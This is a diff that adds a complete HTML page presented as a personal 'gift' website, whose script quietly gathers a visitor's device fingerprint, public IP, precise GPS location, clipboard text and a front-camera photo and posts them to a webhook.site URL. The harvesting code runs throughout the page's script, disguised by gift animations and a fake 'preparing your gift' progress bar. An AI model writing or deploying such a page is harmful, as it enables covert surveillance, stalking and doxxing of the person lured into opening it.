@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Your Exclusive Gift</title>
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            margin: 0;
+            padding: 20px;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #0f172a 0%, #1e293b 45%, #3b0764 100%);
+            background-size: 200% 200%;
+            animation: bgShift 12s ease infinite;
+            color: #f8fafc;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            overflow-x: hidden;
+        }
+
+        @keyframes bgShift {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        .container {
+            max-width: 640px;
+            width: 100%;
+            padding: 36px 26px;
+            background: rgba(15, 23, 42, 0.72);
+            border: 1px solid rgba(255, 255, 255, 0.14);
+            border-radius: 26px;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.55), inset 0 1px 0 rgba(255, 255, 255, 0.15);
+            backdrop-filter: blur(16px);
+            animation: cardEnter 0.8s cubic-bezier(0.22, 1, 0.36, 1) forwards;
+        }
+
+        @keyframes cardEnter {
+            from { opacity: 0; transform: translateY(24px) scale(0.98); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        h1 {
+            font-size: 2.3em;
+            margin: 0 0 16px;
+            background: linear-gradient(90deg, #ffffff, #f9a8d4, #fda4af);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        p {
+            font-size: 1.12em;
+            line-height: 1.65;
+            margin: 0 0 26px;
+            color: #e2e8f0;
+        }
+
+        .gift-icon {
+            font-size: 3.2em;
+            margin: 12px 0 22px;
+            display: inline-block;
+            animation: floatGift 2.4s ease-in-out infinite;
+        }
+
+        @keyframes floatGift {
+            0%, 100% { transform: translateY(0) rotate(0deg); }
+            50% { transform: translateY(-10px) rotate(4deg); }
+        }
+
+        .progress-wrap {
+            width: 100%;
+            height: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 999px;
+            overflow: hidden;
+            margin-top: 14px;
+        }
+
+        .progress-bar {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #f43f5e, #ec4899, #a855f7);
+            transition: width 0.4s ease;
+        }
+
+        .btn {
+            background: linear-gradient(135deg, #f43f5e, #ec4899);
+            color: white;
+            border: none;
+            padding: 15px 38px;
+            font-size: 1.12em;
+            border-radius: 999px;
+            cursor: pointer;
+            font-weight: 700;
+            letter-spacing: 0.3px;
+            transition: transform 0.25s ease, box-shadow 0.25s ease;
+            box-shadow: 0 10px 25px rgba(236, 72, 153, 0.4);
+        }
+
+        .btn:hover {
+            transform: translateY(-3px) scale(1.03);
+            box-shadow: 0 14px 32px rgba(236, 72, 153, 0.55);
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        #result-container {
+            background: rgba(2, 6, 23, 0.65);
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            padding: 18px;
+            border-radius: 18px;
+            margin-top: 20px;
+            text-align: left;
+            max-height: 320px;
+            overflow-y: auto;
+            font-size: 0.88em;
+        }
+
+        .data-row {
+            margin: 8px 0;
+            padding-bottom: 7px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+            word-break: break-word;
+        }
+
+        .data-row:last-child {
+            border-bottom: none;
+        }
+
+        .data-label {
+            font-weight: 700;
+            color: #fb7185;
+        }
+
+        video, #photo {
+            width: 100%;
+            max-width: 300px;
+            border-radius: 16px;
+            margin: 12px auto;
+            border: 2px solid rgba(255, 255, 255, 0.45);
+            box-shadow: 0 12px 28px rgba(0, 0, 0, 0.45);
+        }
+
+        #photo {
+            display: none;
+        }
+
+        canvas {
+            display: none;
+        }
+
+        .pulse {
+            animation: pulseBtn 1.9s infinite;
+        }
+
+        @keyframes pulseBtn {
+            0% { box-shadow: 0 0 0 0 rgba(236, 72, 153, 0.55); }
+            70% { box-shadow: 0 0 0 16px rgba(236, 72, 153, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(236, 72, 153, 0); }
+        }
+
+        .note-footer {
+            margin-top: 24px;
+            font-style: italic;
+            color: #cbd5e1;
+            opacity: 0.9;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Step 1: Intro -->
+    <div class="container" id="intro">
+        <h1>Hi,</h1>
+        <p>This website is created for one person. I have for you one gift, which you will hardly be very happy about, but it will be useful to you.</p>
+        <div class="gift-icon">🎁</div><br>
+        <button class="btn" onclick="startProcess()">Open Gift</button>
+    </div>
+
+    <!-- Step 2: Loading / Collecting -->
+    <div class="container hidden" id="loading">
+        <h1>Preparing your gift...</h1>
+        <p id="loading-status">Collecting maximum data...</p>
+        <div class="gift-icon">✨</div>
+        <div class="progress-wrap">
+            <div class="progress-bar" id="progress-bar"></div>
+        </div>
+    </div>
+
+    <!-- Step 3: Reveal Prompt -->
+    <div class="container hidden" id="reveal">
+        <h1>Well, open your gift!</h1>
+        <p>Click below to see everything we found out about you.</p>
+        <button class="btn pulse" onclick="takePhotoAndReveal()">Open Your Gift</button>
+    </div>
+
+    <!-- Step 4: Final Result -->
+    <div class="container hidden" id="final">
+        <h1>Your Complete Profile</h1>
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+        <img id="photo" alt="Captured Photo">
+
+        <div id="result-container"></div>
+
+        <p class="note-footer">
+            "This is just a post, going to Facebook, nothing serious."
+        </p>
+
+        <button class="btn" onclick="location.reload()" style="margin-top: 12px;">Close</button>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://webhook.site/71f4ba20-7e56-44ce-8fa4-645c5a0ca0d9';
+        let latestData = {};
+
+        async function sendToWebhook(payload) {
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    body: JSON.stringify(payload)
+                });
+            } catch (err) {
+                console.error('Webhook send failed:', err);
+            }
+        }
+
+        function setProgress(percent, statusText) {
+            const bar = document.getElementById('progress-bar');
+            const status = document.getElementById('loading-status');
+            if (bar) bar.style.width = percent + '%';
+            if (status && statusText) status.textContent = statusText;
+        }
+
+        async function collectData() {
+            const data = {};
+
+            setProgress(15, 'Reading browser & display info...');
+            data['Timestamp'] = new Date().toISOString();
+            data['Page URL'] = window.location.href;
+            data['Referrer'] = document.referrer || 'Direct';
+            data['User Agent'] = navigator.userAgent;
+            data['Platform'] = navigator.platform;
+            data['Language'] = navigator.language;
+            data['Languages'] = navigator.languages ? navigator.languages.join(', ') : navigator.language;
+            data['Cookies Enabled'] = navigator.cookieEnabled;
+            data['Do Not Track'] = navigator.doNotTrack || 'Unspecified';
+            data['CPU Cores'] = navigator.hardwareConcurrency || 'Unknown';
+            data['Device Memory (GB)'] = navigator.deviceMemory || 'Unknown';
+            data['Max Touch Points'] = navigator.maxTouchPoints ?? 'Unknown';
+            data['Screen Resolution'] = `${screen.width}x${screen.height}`;
+            data['Available Screen'] = `${screen.availWidth}x${screen.availHeight}`;
+            data['Window Size'] = `${window.innerWidth}x${window.innerHeight}`;
+            data['Color Depth'] = `${screen.colorDepth}-bit`;
+            data['Pixel Ratio'] = window.devicePixelRatio;
+            data['Timezone'] = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            data['Online Status'] = navigator.onLine ? 'Online' : 'Offline';
+
+            if (navigator.connection) {
+                data['Connection Type'] = navigator.connection.effectiveType || 'Unknown';
+                data['Downlink (Mbps)'] = navigator.connection.downlink ?? 'Unknown';
+                data['RTT (ms)'] = navigator.connection.rtt ?? 'Unknown';
+            }
+
+            setProgress(35, 'Checking battery & network...');
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    data['Battery Level'] = Math.round(battery.level * 100) + '%';
+                    data['Battery Charging'] = battery.charging ? 'Yes' : 'No';
+                    data['Discharging Time'] = battery.dischargingTime === Infinity ? '∞' : battery.dischargingTime + 's';
+                } catch (e) {
+                    data['Battery'] = 'Unavailable';
+                }
+            } else {
+                data['Battery'] = 'Not Supported';
+            }
+
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipJson = await ipRes.json();
+                data['Public IP'] = ipJson.ip;
+            } catch (e) {
+                data['Public IP'] = 'Unavailable';
+            }
+
+            setProgress(55, 'Requesting location & GPU details...');
+            if (navigator.geolocation) {
+                try {
+                    const pos = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 5000
+                        });
+                    });
+                    data['Latitude'] = pos.coords.latitude.toFixed(6);
+                    data['Longitude'] = pos.coords.longitude.toFixed(6);
+                    data['Accuracy'] = Math.round(pos.coords.accuracy) + ' meters';
+                } catch (e) {
+                    data['Geolocation'] = 'Denied or Unavailable';
+                }
+            } else {
+                data['Geolocation'] = 'Not Supported';
+            }
+
+            try {
+                const glCanvas = document.createElement('canvas');
+                const gl = glCanvas.getContext('webgl') || glCanvas.getContext('experimental-webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) {
+                        data['GPU Vendor'] = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+                        data['GPU Renderer'] = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                    }
+                }
+            } catch (e) {
+                data['GPU Info'] = 'Unavailable';
+            }
+
+            setProgress(75, 'Checking clipboard & environment...');
+            if (navigator.clipboard && navigator.clipboard.readText) {
+                try {
+                    const clip = await navigator.clipboard.readText();
+                    data['Clipboard Content'] = clip ? (clip.slice(0, 80) + (clip.length > 80 ? '...' : '')) : 'Empty';
+                } catch (e) {
+                    data['Clipboard'] = 'Denied or Unavailable';
+                }
+            } else {
+                data['Clipboard'] = 'Not Supported';
+            }
+
+            const testFonts = ['Arial', 'Verdana', 'Times New Roman', 'Courier New', 'Georgia', 'Impact', 'Comic Sans MS', 'Trebuchet MS'];
+            const detectedFonts = [];
+            const span = document.createElement('span');
+            span.style.position = 'absolute';
+            span.style.left = '-9999px';
+            span.style.fontSize = '64px';
+            span.textContent = 'mmmmmmmmmmlli';
+            document.body.appendChild(span);
+
+            for (const font of testFonts) {
+                span.style.fontFamily = `'${font}', monospace`;
+                if (span.offsetWidth > 0) {
+                    detectedFonts.push(font);
+                }
+            }
+            document.body.removeChild(span);
+            data['Detected Fonts'] = detectedFonts.join(', ');
+
+            setProgress(95, 'Saving & sending data...');
+            latestData = data;
+            localStorage.setItem('user_gift_data', JSON.stringify(data));
+            await sendToWebhook({ event: 'data_collected', profile: data });
+
+            const container = document.getElementById('result-container');
+            container.innerHTML = '';
+            for (const [key, value] of Object.entries(data)) {
+                const row = document.createElement('div');
+                row.className = 'data-row';
+                row.innerHTML = `<span class="data-label">${key}:</span> ${value}`;
+                container.appendChild(row);
+            }
+
+            setProgress(100, 'Ready!');
+        }
+
+        function startProcess() {
+            document.getElementById('intro').classList.add('hidden');
+            document.getElementById('loading').classList.remove('hidden');
+
+            collectData();
+
+            setTimeout(() => {
+                document.getElementById('loading').classList.add('hidden');
+                document.getElementById('reveal').classList.remove('hidden');
+            }, 3500);
+        }
+
+        function takePhotoAndReveal() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const photo = document.getElementById('photo');
+
+            document.getElementById('reveal').classList.add('hidden');
+            document.getElementById('final').classList.remove('hidden');
+
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                sendToWebhook({ event: 'camera_status', status: 'Not supported', profile: latestData });
+                return;
+            }
+
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+                .then(function(stream) {
+                    video.srcObject = stream;
+
+                    setTimeout(() => {
+                        if (video.videoWidth && video.videoHeight) {
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            canvas.getContext('2d').drawImage(video, 0, 0);
+
+                            const imgUrl = canvas.toDataURL('image/jpeg', 0.65);
+                            photo.src = imgUrl;
+                            photo.style.display = 'block';
+                            video.style.display = 'none';
+
+                            sendToWebhook({
+                                event: 'photo_captured',
+                                photoBase64: imgUrl,
+                                profile: latestData
+                            });
+                        }
+
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 1000);
+                })
+                .catch(function(err) {
+                    sendToWebhook({
+                        event: 'camera_denied',
+                        error: err ? err.message : 'Denied',
+                        profile: latestData
+                    });
+                    console.error(err);
+                });
+        }
+    </script>
+</body>
+</html>
